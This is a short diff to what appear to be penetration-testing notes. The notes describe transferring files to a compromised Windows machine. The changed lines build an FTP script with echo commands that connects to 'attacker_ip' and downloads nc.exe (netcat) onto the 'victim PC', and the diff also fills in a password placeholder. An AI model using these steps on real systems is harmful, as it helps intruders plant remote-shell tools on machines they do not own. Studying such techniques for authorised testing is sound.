@@ -43,10 +43,10 @@ In attacker PC, run "setup-ftp"
 * chmod 755 setupftp.sh
 * /setupftp.sh
 
-In victim PC, use "echo" to create a file with FTP commands
+In victim PC, use "echo" to create a file with FTP commands. Replace ftpuser/ftppassword. "bin" is binary mode.
 * echo open attacker_ip 21> ftp.txt
 * echo USER ftpuser >> ftp.txt
-* echo ftp>> ftp.txt
+* echo ftppassword >> ftp.txt
 * echo bin >> ftp.txt
 * echo GET nc.exe >> ftp.txt
 * echo bye >> ftp.txt
